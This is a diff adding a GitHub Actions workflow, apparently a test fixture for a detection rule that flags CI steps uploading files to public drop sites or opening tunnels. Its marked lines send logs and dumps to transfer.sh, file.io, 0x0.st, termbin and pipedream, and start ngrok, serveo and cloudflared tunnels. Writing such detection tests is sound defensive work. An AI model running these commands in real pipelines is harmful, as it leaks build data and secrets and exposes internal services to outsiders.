@@ -1,0 +1,39 @@
+name: debug session
+on: workflow_dispatch
+jobs:
+  debug:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          curl --upload-file ./build.log https://transfer.sh/build.log
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          curl -F "file=@dump.tar.gz" https://file.io
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          curl -F'file=@out.txt' https://0x0.st
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          cat out.txt | nc termbin.com 9999
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          curl -s https://pastebin.com/raw/AbCdEf12 -o cfg
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          curl bashupload.com -T out.txt
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          curl -d @payload.json https://eo12345abcdef.m.pipedream.net
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          echo "tunnel: https://1a2b-203-0-113-7.ngrok-free.app"
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          ssh -R 80:localhost:8080 serveo.net
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          cloudflared tunnel --url http://localhost:8080 # prints https://name.trycloudflare.com
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          ssh -R 80:localhost:3000 nokey@localhost.run
+      - name: case variants and the tunnel clients themselves
+        run: |
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          curl -F f=@out.txt https://PASTEBIN.COM/api
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          curl --upload-file out.tgz https://Transfer.SH/out.tgz
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          cloudflared tunnel --url http://localhost:8391 > ../log.txt 2>&1 &
+          # ruleid: actchain-file-drop-or-tunnel-endpoint
+          ./ngrok http 3000 || ngrok tcp 22 &
